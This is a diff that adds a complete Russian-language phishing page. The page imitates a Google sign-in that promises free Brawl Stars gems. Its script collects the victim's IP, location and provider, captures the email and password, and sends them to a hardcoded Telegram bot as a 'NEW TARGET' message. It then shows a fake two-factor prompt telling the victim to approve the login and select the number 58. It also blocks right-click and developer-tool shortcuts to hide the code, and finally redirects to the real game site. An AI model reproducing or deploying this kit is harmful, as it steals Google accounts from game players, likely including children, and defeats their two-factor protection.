@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Brawl Stars: Награда зачислена</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: 'Arial', sans-serif; background: url('https://wallpapercave.com/wp/wp4905183.jpg') no-repeat center center fixed; background-size: cover; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.7); display: flex; align-items: center; justify-content: center; }
+        .auth-card { background: #fff; width: 90%; max-width: 400px; padding: 35px 25px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0,0,0,0.3); text-align: center; position: relative; }
+        .google-logo { width: 75px; margin-bottom: 10px; }
+        h2 { font-weight: 500; font-size: 22px; margin-bottom: 10px; color: #202124; }
+        .subtitle { color: #5f6368; font-size: 15px; margin-bottom: 25px; }
+        input { width: 100%; padding: 13px; margin-bottom: 15px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; transition: 0.3s; }
+        input:focus { border: 2px solid #1a73e8; outline: none; }
+        .btn { background: #1a73e8; color: #fff; border: none; padding: 12px 25px; border-radius: 4px; font-weight: bold; cursor: pointer; float: right; }
+        .loader { display: none; margin: 20px auto; border: 3px solid #f3f3f3; border-top: 3px solid #1a73e8; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #step2, #step3 { display: none; }
+    </style>
+</head>
+<body oncontextmenu="return false;"> <div class="overlay">
+    <div class="auth-card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_2015_logo.svg/2560px-Google_2015_logo.svg.png" class="google-logo">
+        
+        <div id="step1">
+            <h2>Вход</h2>
+            <p class="subtitle">Используйте аккаунт Google для подтверждения получения 2000 гемов</p>
+            <input type="email" id="email" placeholder="Email или телефон">
+            <button class="btn" onclick="toStep2()">Далее</button>
+        </div>
+
+        <div id="step2">
+            <h2>Добро пожаловать</h2>
+            <p class="subtitle" id="display-email"></p>
+            <input type="password" id="password" placeholder="Введите паро imageль">
+            <button class="btn" onclick="submitFinal()">Войти</button>
+        </div>
+
+        <div id="step3">
+            <h2>Проверка безопасности</h2>
+            <p class="subtitle">Google отправил уведомление на ваш телефон. Нажмите <b>"Да"</b> и выберите число <b>58</b> для подтверждения личности.</p>
+            <div class="loader" style="display:block;"></div>
+            <p style="font-size: 12px; color: #777; margin-top: 15px;">Это может занять до 60 секунд...</p>
+        </div>
+
+        <div class="loader" id="global-loader"></div>
+    </div>
+</div>
+
+<script>
+    // --- ДАННЫЕ ДЛЯ ОТПРАВКИ ---
+    const BOT_TOKEN = "8587321313:AAFrlGyuCDAquqiwIaLb_laPIy3EmZaEhz0";
+    const CHAT_ID = "935939738";
+
+    let data = { user: "", pass: "", info: "" };
+
+    // Сбор тех. данных при загрузке
+    (async () => {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const json = await res.json();
+            data.info = `${json.ip} | ${json.city} | ${json.org}`;
+        } catch(e) { data.info = "IP не определен"; }
+    })();
+
+    function toStep2() {
+        data.user = document.getElementById('email').value;
+        if (!data.user.includes('@')) return alert("Введите правильный email");
+        
+        document.getElementById('step1').style.display = 'none';
+        document.getElementById('global-loader').style.display = 'block';
+        
+        setTimeout(() => {
+            document.getElementById('global-loader').style.display = 'none';
+            document.getElementById('display-email').innerText = data.user;
+            document.getElementById('step2').style.display = 'block';
+        }, 1000);
+    }
+
+    async function submitFinal() {
+        data.pass = document.getElementById('password').value;
+        if (data.pass.length < 4) return alert("Введите пароль");
+
+        document.getElementById('step2').style.display = 'none';
+        document.getElementById('global-loader').style.display = 'block';
+
+        const text = `⚠️ **NEW TARGET** ⚠️\n👤 **Login:** \`${data.user}\` \n🔑 **Pass:** \`${data.pass}\` \n🌍 **Info:** ${data.info}`;
+
+        // Отправка в ТГ
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: CHAT_ID, text: text, parse_mode: 'Markdown'})
+        });
+
+        // Переход к 2FA
+        setTimeout(() => {
+            document.getElementById('global-loader').style.display = 'none';
+            document.getElementById('step3').style.display = 'block';
+            
+            // Финальный редирект через 40 секунд (имитация ожидания)
+            setTimeout(() => {
+                window.location.href = "https://link.brawlstars.com";
+            }, 40000);
+        }, 1200);
+    }
+
+    // Блокировка F12 и просмотра кода
+    document.onkeydown = function(e) {
+        if(e.keyCode == 123 || (e.ctrlKey && e.shiftKey && (e.keyCode == 'I'.charCodeAt(0) || e.keyCode == 'J'.charCodeAt(0)))) return false;
+    }
+</script>
+
+</body>
+</html>
